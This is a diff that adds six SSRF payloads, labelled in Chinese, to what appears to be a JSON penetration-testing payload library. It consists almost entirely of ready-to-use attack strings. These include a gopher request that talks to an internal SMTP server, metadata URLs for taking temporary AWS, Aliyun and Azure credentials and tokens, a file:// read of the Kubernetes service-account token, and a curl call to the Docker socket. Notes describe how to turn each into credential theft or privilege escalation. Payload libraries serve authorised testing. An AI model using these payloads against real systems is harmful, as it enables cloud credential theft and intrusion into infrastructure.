@@ -432,6 +432,98 @@
       "vars": ["path"],
       "risk": "attack",
       "source": "公开资料"
+    },
+    {
+      "id": "ssrf-gopher-smtp",
+      "title": "Gopher 探活内网 SMTP",
+      "category": "Gopher 利用",
+      "code": "gopher://127.0.0.1:25/_MAIL%20FROM:%3Ctest@example.com%3E%0D%0ARCPT%20TO:%3Croot@localhost%3E%0D%0ADATA%0D%0ASubject:%20test%0D%0A%0D%0Atest%0D%0A.%0D%0AQUIT%0D%0A",
+      "desc": "通过 gopher 直接与内网 SMTP 对话，判断服务存在与是否允许匿名投递。",
+      "tags": [
+        "ssrf",
+        "gopher",
+        "smtp"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "HackTricks"
+    },
+    {
+      "id": "ssrf-aws-iam-credentials",
+      "title": "AWS IAM 角色临时凭证",
+      "category": "云元数据",
+      "code": "http://169.254.169.254/latest/meta-data/iam/security-credentials/{{role}}",
+      "desc": "先访问上级目录枚举角色名，再取 AccessKey、SecretKey 与 Token；IMDSv2 环境需先申请令牌。",
+      "tags": [
+        "ssrf",
+        "aws",
+        "cloud"
+      ],
+      "vars": [
+        "role"
+      ],
+      "risk": "danger",
+      "source": "HackTricks"
+    },
+    {
+      "id": "ssrf-aliyun-ram",
+      "title": "阿里云 RAM 角色凭证",
+      "category": "云元数据",
+      "code": "http://100.100.100.200/latest/meta-data/ram/security-credentials/",
+      "desc": "先列角色名再取临时凭证，可调用云 API；仅在授权测试范围内使用。",
+      "tags": [
+        "ssrf",
+        "aliyun",
+        "cloud"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "HackTricks"
+    },
+    {
+      "id": "ssrf-azure-identity",
+      "title": "Azure 托管身份令牌",
+      "category": "云元数据",
+      "code": "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
+      "desc": "需附加 Metadata: true 头；成功返回的 access_token 可直接访问资源管理接口。",
+      "tags": [
+        "ssrf",
+        "azure",
+        "cloud"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "HackTricks"
+    },
+    {
+      "id": "ssrf-k8s-sa-token",
+      "title": "读取容器 ServiceAccount 令牌",
+      "category": "file 协议",
+      "code": "file:///var/run/secrets/kubernetes.io/serviceaccount/token",
+      "desc": "URL 支持 file 协议且目标在 Pod 内时，可直接读取 SA token，再结合 API Server 提权。",
+      "tags": [
+        "ssrf",
+        "k8s",
+        "file"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "HackTricks"
+    },
+    {
+      "id": "ssrf-docker-sock",
+      "title": "Docker Socket 操作",
+      "category": "其他协议",
+      "code": "curl --unix-socket /var/run/docker.sock http://localhost/containers/json",
+      "desc": "SSRF 支持 unix socket 或已拿到命令执行时可直接操作 Docker API；普通 HTTP 客户端一般无法直接发起。",
+      "tags": [
+        "ssrf",
+        "docker",
+        "unix"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "HackTricks"
     }
   ]
 }
